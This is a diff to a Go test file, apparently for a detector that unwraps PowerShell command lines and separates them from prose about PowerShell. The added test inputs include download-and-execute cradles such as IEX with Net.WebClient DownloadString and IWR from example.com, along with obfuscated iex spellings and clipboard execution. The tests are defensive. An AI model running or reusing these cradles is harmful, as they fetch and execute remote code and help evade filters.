@@ -187,6 +187,8 @@ func TestUnwrapWmicRundll(t *testing.T) {
 // script does not become a sentence for its words.
 func TestUnwrapProse(t *testing.T) {
 	checkNot(t, `PowerShell Get-ChildItem cmdlet`, `PowerShell Get-ChildItem and Get-Item are cmdlets`, `PowerShell gci is an alias`,
+		`PowerShell cmdlet(s) are installed`, `PowerShell Get-ChildItem's parameters are listed below`, `PowerShell type(s) supported`, `PowerShell Invoke-WebRequest(IWR) downloads a file`,
+		`PowerShell IEX(alias) runs a string`, `PowerShell Get-ChildItem() is not how you call it`,
 		`powershell Get-Process returns every process on the machine`,
 		`PowerShell uses $env:PATH to look up programs`, `PowerShell 5.1 and Invoke-WebRequest are installed`,
 		`PowerShell -Command lets you run a script`, `PowerShell -Command runs the text that you give it.`,
@@ -198,7 +200,10 @@ func TestUnwrapProse(t *testing.T) {
 	for _, code := range []string{
 		`Write-Host this is the end`, `echo and that is all you get`, `Get-Command cmd`, `$a = 1; $a`, `(gc a.txt) -join ''`, `(1..3)|%{$_}`,
 		`[Convert]::ToInt32(1)`, `.\a.ps1 is it`, `. .\a.ps1`, `&('i'+'ex') 1`, `.( 'i'+'ex') 1`, `if ($x) {1}`, `foreach($i in 1){$i}`,
-		`sleep 5; iex $x`, `foo; iex $x`, `i''ex 'a'`, "i`ex $x", "I`Nvoke-ExpressIon 1", `1..3 | % {$_}`, `C:\x\a.exe is`, `-join $x`,
+		`sleep 5; iex $x`, `foo; iex $x`, `foo;iex('a')`,
+		`IEX(New-Object Net.WebClient).DownloadString('http://example.com/h1')`, `iex('Write-'+'Host h2')`, `IEX(IWR('http://example.com/h4'))`,
+		`Invoke-Expression(New-Object Net.WebClient).DownloadString('http://example.com/h6')`, "I`E`X('Write-'+'Host h9')", `iex(Get-Clipboard)`, `iex(gcb)`,
+		`iex$x`, `gc'a.txt'`, `sleep(5)`, `i''ex 'a'`, "i`ex $x", "I`Nvoke-ExpressIon 1", `1..3 | % {$_}`, `C:\x\a.exe is`, `-join $x`,
 	} {
 		if !strings.HasPrefix(code, "-") {
 			checkUnwrap(t, []wantCase{{`powershell -nop ` + code, "ps", code}})
